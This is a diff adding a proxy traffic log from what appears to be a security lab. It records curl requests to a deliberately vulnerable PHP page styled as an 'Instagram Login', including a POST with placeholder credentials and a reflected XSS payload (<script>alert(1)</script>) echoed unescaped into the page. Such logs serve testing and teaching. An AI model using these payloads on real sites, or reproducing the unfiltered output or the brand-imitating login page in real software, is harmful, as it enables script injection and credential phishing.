@@ -1,0 +1,91 @@
+[16:35:34.102] Transparent Proxy listening at *:8080.
+[16:35:52.185][10.0.0.3:56676] client connect
+[16:35:52.185][10.0.0.3:56676] server connect 10.0.0.2:80
+10.0.0.3:56676: POST http://10.0.0.2/index.php
+    Host: 10.0.0.2
+    User-Agent: curl/8.18.0
+    Accept: */*
+    Content-Length: 43
+    Content-Type: application/x-www-form-urlencoded
+
+    username: admin
+    password: supersecretpassword
+
+ << 200 OK 512b
+    Date: Wed, 11 Mar 2026 16:35:52 GMT
+    Server: Apache/2.4.56 (Debian)
+    X-Powered-By: PHP/8.0.30
+    Vary: Accept-Encoding
+    Content-Length: 512
+    Content-Type: text/html; charset=UTF-8
+
+    <!DOCTYPE html>
+    <html>
+    <head>
+      <title>Instagram Login</title>
+    </head>
+    <body>
+      <h2>Login to Instagram</h2>
+      <!-- Уязвимость XSS: вывод параметра name без фильтрации -->
+      <form action="login.php" method="POST">
+        <label>Username:</label>
+        <br>
+        <input type="text" name="username">
+        <br>
+        <label>Password:</label>
+        <br>
+        <input type="password" name="password">
+        <br>
+        <br>
+        <input type="submit" value="Login">
+      </form>
+    </body>
+    </html>
+
+[16:35:52.216][10.0.0.3:56676] client disconnect
+[16:35:52.216][10.0.0.3:56676] server disconnect 10.0.0.2:80
+[16:37:05.556][10.0.0.3:47800] client connect
+[16:37:05.556][10.0.0.3:47800] server connect 10.0.0.2:80
+10.0.0.3:47800: GET http://10.0.0.2/index.php?name=<script>alert(1)</script>
+    Host: 10.0.0.2
+    User-Agent: curl/8.18.0
+    Accept: */*
+
+    name: <script>alert(1)</script>
+
+ << 200 OK 556b
+    Date: Wed, 11 Mar 2026 16:37:05 GMT
+    Server: Apache/2.4.56 (Debian)
+    X-Powered-By: PHP/8.0.30
+    Vary: Accept-Encoding
+    Content-Length: 556
+    Content-Type: text/html; charset=UTF-8
+
+    <!DOCTYPE html>
+    <html>
+    <head>
+      <title>Instagram Login</title>
+    </head>
+    <body>
+      <h2>Login to Instagram</h2>
+      <!-- Уязвимость XSS: вывод параметра name без фильтрации -->
+      <h3>
+        Welcome,
+        <script>alert(1)</script>
+        !
+      </h3>
+      <form action="login.php" method="POST">
+        <label>Username:</label>
+        <br>
+        <input type="text" name="username">
+        <br>
+        <label>Password:</label>
+        <br>
+        <input type="password" name="password">
+        <br>
+        <br>
+        <input type="submit" value="Login">
+      </form>
+    </body>
+    </html>
+
